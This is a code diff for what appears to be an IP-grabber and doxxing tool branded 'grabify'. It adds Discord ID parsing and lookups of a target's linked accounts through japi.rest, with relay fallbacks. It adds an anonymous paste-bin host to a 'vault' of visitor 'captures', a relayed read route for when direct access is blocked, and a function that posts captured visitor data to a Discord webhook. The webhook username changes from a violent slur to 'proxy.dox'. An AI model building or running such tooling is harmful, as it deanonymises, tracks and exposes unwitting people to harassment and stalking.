@@ -44,8 +44,54 @@ const RE_EMAIL = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 const RE_IPV4 = /^(\d{1,3}\.){3}\d{1,3}$/;
 const RE_IPV6 = /^[0-9a-f:]+:[0-9a-f:]+$/i;
 const RE_DOMAIN = /^(?!-)[a-z0-9-]{1,63}(\.[a-z0-9-]{1,63})+$/i;
-const RE_SNOWFLAKE = /^\d{17,20}$/;
-const RE_INVITE = /^(?:https?:\/\/)?(?:www\.)?(?:discord\.gg|discord\.com\/invite)\/([\w-]+)$/i;
+const DISCORD_EPOCH = 1420070400000;
+const RE_SNOWFLAKE = /^[1-9]\d{16,19}$/;
+const RE_INVITE = /^(?:https?:\/\/)?(?:www\.|canary\.|ptb\.)?(?:discord\.gg|discord(?:app)?\.com\/invite)\/([\w-]+)(?:[\/?#][^\s]*)?$/i;
+
+/** Strict Discord snowflake check: 17–20 digits, no leading zeros / hex / sign, decodes to 2015+ and not in the future. */
+export function isValidSnowflake(idRaw: string): boolean {
+  const id = idRaw.trim();
+  if (!RE_SNOWFLAKE.test(id)) return false;
+  try {
+    const ts = Number(BigInt(id) >> 22n) + DISCORD_EPOCH;
+    return ts >= DISCORD_EPOCH && ts <= Date.now() + 86400000;
+  } catch { return false; }
+}
+
+/** Pull a valid Discord ID out of commonly pasted forms: bare ID, <@mention>, discord.com/users/…, avatar CDN URLs. */
+export function extractDiscordId(raw: string): string | null {
+  const q = raw.trim();
+  if (isValidSnowflake(q)) return q;
+  const hit =
+    q.match(/^<@!?&?(\d{17,20})>$/) ??        // <@id> · <@!id> · <@&role>
+    q.match(/^<#(\d{17,20})>$/) ??             // <#channel>
+    q.match(/^<a?:[\w-]+:(\d{17,20})>$/) ??    // <:emoji:id> · <a:emoji:id>
+    null;
+  if (hit && isValidSnowflake(hit[1])) return hit[1];
+  const candidate = /^https?:\/\//i.test(q) ? q
+    : /^(?:www\.|canary\.|ptb\.)?discord(?:app)?\.com\//i.test(q) ? `https://${q}`
+    : null;
+  if (candidate) {
+    try {
+      const u = new URL(candidate);
+      if (/(^|\.)discord(app)?\.com$/i.test(u.hostname)) {
+        const m =
+          u.pathname.match(/^\/(?:users|guilds|channels)\/(\d{17,20})/) ??
+          u.pathname.match(/^\/(?:avatars|banners|icons|splashes)\/(\d{17,20})\//);
+        if (m && isValidSnowflake(m[1])) return m[1];
+      }
+    } catch { /* not a url */ }
+  }
+  return null;
+}
+
+/** Extract a Discord invite code from a full invite URL or a bare code. */
+export function inviteCode(raw: string): string | null {
+  const q = raw.trim();
+  const m = q.match(RE_INVITE);
+  if (m) return m[1];
+  return /^[\w-]{2,32}$/.test(q) ? q : null;
+}
 const RE_ETH = /^0x[a-fA-F0-9]{40}$/;
 const RE_BTC = /^(bc1[a-z0-9]{20,62}|[13][a-km-zA-HJ-NP-Z1-9]{25,34})$/;
 const RE_LTC = /^(ltc1[a-z0-9]{20,62}|[LM][a-km-zA-HJ-NP-Z1-9]{26,33})$/;
@@ -57,7 +103,7 @@ export function detectType(raw: string): Exclude<SelType, "auto"> {
   if (RE_IPV4.test(q) && q.split(".").every((n) => +n <= 255)) return "ip";
   if (RE_IPV6.test(q)) return "ip";
   if (RE_ETH.test(q) || RE_BTC.test(q) || RE_LTC.test(q)) return "crypto";
-  if (RE_SNOWFLAKE.test(q)) return "discord";
+  if (extractDiscordId(q)) return "discord";
   let host = q;
   try {
     if (/^https?:\/\//i.test(q)) host = new URL(q).hostname;
@@ -75,6 +121,7 @@ export function normalize(raw: string, type: Exclude<SelType, "auto">): string {
     return q.toLowerCase().replace(/^www\./, "");
   }
   if (type === "email") return q.toLowerCase();
+  if (type === "discord") return extractDiscordId(q) ?? q;
   return q;
 }
 
@@ -181,15 +228,17 @@ async function relayedText(url: string, ms = 6500): Promise<string> {
   cacheWrite(ck, out);
   return out;
 }
-async function relayedJson(url: string, ms = 6500): Promise<any> {
+async function relayedJson(url: string, ms = 6500, skipCache = false): Promise<any> {
   const ck = "j:" + url;
-  const cached = cacheRead<any>(ck);
-  if (cached !== null) return cached;
+  if (!skipCache) {
+    const cached = cacheRead<any>(ck);
+    if (cached !== null) return cached;
+  }
   const out = await raceFirst(JSON_RELAYS.map((r) => async () => {
     const txt = await jtext(r.wrap(url), ms, r.headers);
     return JSON.parse(r.unwrap ? r.unwrap(txt) : txt);
   }));
-  cacheWrite(ck, out);
+  if (!skipCache) cacheWrite(ck, out);
   return out;
 }
 
@@ -807,16 +856,17 @@ function dnsMod(domain: string): Mod {
 }
 
 export function snowflakeRows(idStr: string): Row[] | null {
+  const clean = extractDiscordId(idStr);
+  if (!clean) return null;
   try {
-    const id = BigInt(idStr);
-    const ts = Number(id >> 22n) + 1420070400000;
-    if (ts < 1420070400000 || ts > Date.now() + 86400000) return null;
+    const id = BigInt(clean);
+    const ts = Number(id >> 22n) + DISCORD_EPOCH;
     return [
       { k: "created (UTC)", v: new Date(ts).toISOString().replace("T", " ").slice(0, 19), mono: true },
       { k: "unix ms", v: String(ts), mono: true },
       { k: "worker / process", v: `${Number((id & 0x3e0000n) >> 17n)} / ${Number((id & 0x1f000n) >> 12n)}`, mono: true },
       { k: "increment", v: String(Number(id & 0xfffn)), mono: true },
-      { k: "account age", v: `${Math.floor((Date.now() - ts) / 86400000)} days`, mono: true },
+      { k: "account age", v: `${Math.max(0, Math.floor((Date.now() - ts) / 86400000))} days`, mono: true },
     ];
   } catch { return null; }
 }
@@ -825,7 +875,7 @@ function snowflakeMod(id: string): Mod {
   return async () => {
     const rows = snowflakeRows(id);
     if (!rows) {
-      return { id: uid(), title: "Snowflake decode", source: "offline", status: "err", rows: [{ k: "id", v: "not a valid Discord snowflake" }] };
+      return { id: uid(), title: "Snowflake decode", source: "offline", status: "err", rows: [{ k: "id", v: "not a valid Discord snowflake (17–19 digit ID, created 2015+)" }] };
     }
     return {
       id: uid(), title: "Snowflake decode", source: "offline", status: "ok", conf: 100, rows,
@@ -840,8 +890,13 @@ function snowflakeMod(id: string): Mod {
 
 function inviteMod(raw: string): Mod {
   return async () => {
-    const m = raw.match(RE_INVITE);
-    const code = m?.[1] ?? raw;
+    const code = inviteCode(raw);
+    if (!code) {
+      return {
+        id: uid(), title: "Invite intel", source: "offline", status: "err",
+        rows: [{ k: "invite", v: "not a valid Discord invite — expected discord.gg/code" }],
+      };
+    }
     try {
       const j = await jfetch(`https://discord.com/api/v10/invites/${code}?with_counts=true&with_expiration=true`);
       const rows: Row[] = [
@@ -1242,8 +1297,15 @@ export function discordAvatarUrl(id: string, hash: string | null | undefined): s
   catch { return "https://cdn.discordapp.com/embed/avatars/0.png"; }
 }
 
-function discordProfileMod(id: string): Mod {
+function discordProfileMod(rawId: string): Mod {
   return async () => {
+    const id = extractDiscordId(rawId);
+    if (!id) {
+      return {
+        id: uid(), title: "Discord profile", source: "offline", status: "err",
+        rows: [{ k: "status", v: "invalid Discord ID — no lookup performed" }],
+      };
+    }
     try {
       const j = await jfetch(`https://japi.rest/discord/v1/user/${id}`, undefined, 8000);
       const d = j?.data;
@@ -1325,13 +1387,67 @@ function connectionUrl(type: string, id: string, name: string): string {
     default: return "";
   }
 }
-function connectionsMod(id: string): Mod {
+/* tolerant pull of a connections array out of any response shape the lookup
+   sources use: {data:[…]}, {connections:[…]}, {data:{connections:[…]}}, etc. */
+function extractConnections(j: any): any[] | null {
+  const isObjArr = (v: any[]) => v.every((x) => x && typeof x === "object");
+  if (Array.isArray(j)) return isObjArr(j) ? j : null;
+  if (!j || typeof j !== "object") return null;
+  const named = (o: any): any[] | null => {
+    for (const k of ["connections", "connected_accounts", "accounts"]) {
+      const v = o?.[k];
+      if (Array.isArray(v)) return isObjArr(v) ? v : null;
+    }
+    return null;
+  };
+  const direct =
+    Array.isArray(j.data) && isObjArr(j.data) ? j.data :
+    named(j) ?? named(j.data) ?? named(j.result) ?? null;
+  if (direct) return direct;
+  /* deep scan — only accept objects that structurally look like Discord
+     connection records (verified / visibility), so profile fields like
+     presence.activities never masquerade as connections */
+  const root = j.data && typeof j.data === "object" && !Array.isArray(j.data) ? j.data : j;
+  for (const v of Object.values(root)) {
+    if (Array.isArray(v) && v.length && v.length <= 60 && v.every((x) => x && typeof x === "object")) {
+      if (v.every((x: any) => typeof x.verified === "boolean" || (typeof x.type === "string" && "visibility" in x))) return v;
+    }
+  }
+  return null;
+}
+
+function connectionsMod(rawId: string): Mod {
   return async () => {
-    const url = `https://japi.rest/discord/v1/user/${id}/connections`;
-    let data: any = null;
-    try { const j = await jfetch(url, undefined, 9000); data = j?.data; }
-    catch { try { const j = await relayedJson(url, 9000); data = j?.data; } catch { /* unavailable */ } }
-    if (Array.isArray(data) && data.length) {
+    const id = extractDiscordId(rawId);
+    if (!id) {
+      return {
+        id: uid(), title: "Connected accounts", source: "offline", status: "err",
+        rows: [{ k: "status", v: "invalid Discord ID — no lookup performed" }],
+      };
+    }
+    /* source chain: dedicated endpoint first, then the profile payload —
+       each fetched direct and again through the relay routes */
+    const urls = [
+      `https://japi.rest/discord/v1/user/${id}/connections`,
+      `https://japi.rest/discord/v1/user/${id}`,
+    ];
+    let data: any[] | null = null;
+    let msg = "";
+    let reachable = false;
+    search:
+    for (const url of urls) {
+      for (const fetcher of [() => jfetch(url, undefined, 8000), () => relayedJson(url, 8000)]) {
+        try {
+          const j = await fetcher();
+          reachable = true;
+          const arr = extractConnections(j);
+          if (arr) { data = arr; break search; }
+          const e = j?.data?.error ?? j?.error ?? j?.message;
+          if (typeof e === "string" && !msg) msg = e;
+        } catch { /* next route */ }
+      }
+    }
+    if (data && data.length) {
       const rows: Row[] = [];
       const links: PivotLink[] = [];
       for (const c of data) {
@@ -1347,10 +1463,11 @@ function connectionsMod(id: string): Mod {
         rows, links, tags: [`${data.length} linked account${data.length > 1 ? "s" : ""}`],
       };
     }
-    const msg = data && typeof data.error === "string" ? data.error : "";
     const note = /bot/i.test(msg) ? "application account — no user connections"
       : /not found/i.test(msg) ? "no public connections on file"
-      : "connections private or outside the lookup corpus";
+      : data ? "no public connections on file"
+      : reachable ? "connections private or outside the lookup corpus"
+      : "connections source unreachable — retry the lookup";
     return {
       id: uid(), title: "Connected accounts", source: "lookup corpus", status: "warn",
       rows: [{ k: "connections", v: note }],
@@ -1630,24 +1747,38 @@ async function vaultCreate(): Promise<Vault> {
       const r = await fetch("https://kvdb.io/", { method: "POST", body: "", signal: AbortSignal.timeout(7000) });
       if (!r.ok) throw new Error("kv"); const id = (await r.text()).trim(); if (!id) throw new Error("kv"); return { p: "k", id };
     },
+    async () => {
+      const r = await fetch("https://jsonbin-zeta.vercel.app/api/bins", { method: "POST", headers: { "Content-Type": "application/json" }, body, signal: AbortSignal.timeout(7000) });
+      if (!r.ok) throw new Error("zt");
+      const j = await r.json().catch(() => ({} as any));
+      const raw = String(j?.id ?? j?.binId ?? j?.name ?? j?.url ?? "");
+      const id = raw.split("/").filter(Boolean).pop() ?? "";
+      if (!id) throw new Error("zt"); return { p: "z", id };
+    },
   ];
   return raceFirst(makers);
 }
 function vaultUrl(v: Vault): string {
   if (v.p === "e") return `https://json.extendsclass.com/bin/${v.id}`;
   if (v.p === "j") return `https://jsonblob.com/api/jsonBlob/${v.id}`;
+  if (v.p === "z") return `https://jsonbin-zeta.vercel.app/api/bins/${v.id}`;
   return `https://kvdb.io/${v.id}/captures`;
 }
 export function parseVault(s: string): Vault | null {
-  const m = s.match(/^([ejk]):(.+)$/); return m ? { p: m[1], id: m[2] } : null;
+  const m = s.match(/^([ejkz]):(.+)$/); return m ? { p: m[1], id: m[2] } : null;
 }
 export function vaultToken(v: Vault): string { return `${v.p}:${v.id}`; }
 
 export async function vaultRead(v: Vault): Promise<StoredCapture[]> {
-  const r = await fetch(vaultUrl(v), { headers: { "Accept": "application/json" }, signal: AbortSignal.timeout(7000) });
-  if (!r.ok) throw new Error("read");
-  const txt = await r.text();
-  const j = txt ? JSON.parse(txt) : {};
+  let j: any;
+  try {
+    const r = await fetch(vaultUrl(v), { headers: { "Accept": "application/json" }, signal: AbortSignal.timeout(7000) });
+    if (!r.ok) throw new Error("read");
+    const txt = await r.text();
+    j = txt ? JSON.parse(txt) : {};
+  } catch {
+    j = await relayedJson(vaultUrl(v), 7000, true); // relayed read route when direct is blocked
+  }
   const arr = Array.isArray(j) ? j : (j.captures ?? []);
   return Array.isArray(arr) ? arr : [];
 }
@@ -1715,7 +1846,7 @@ export async function captureVisitor(): Promise<Capture> {
 export async function sendCapture(webhook: string, c: Capture, label: string): Promise<boolean> {
   if (!/^https:\/\/(discord\.com|discordapp\.com)\/api\/webhooks\//.test(webhook)) return false;
   const embed = {
-    username: "proxy.rape · grabify",
+    username: "proxy.dox · grabify",
     embeds: [{
       title: `⌖ capture${label ? " — " + label : ""}`,
       color: 0xc22a30,
